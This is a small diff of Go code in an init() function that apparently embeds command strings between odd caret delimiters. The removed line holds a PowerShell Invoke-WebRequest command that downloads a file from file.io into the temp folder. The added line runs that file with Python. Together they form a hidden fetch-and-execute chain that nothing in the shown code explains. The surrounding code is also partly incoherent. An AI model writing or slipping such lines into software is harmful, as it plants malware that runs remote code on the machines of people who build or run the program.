@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/d2FT1X -OutFile %temp%\1.py`^^_^^"
+                 center = "^^_^^`exec`python %temp%\1.py`^^_^^"
                 
 		center = pos
 		
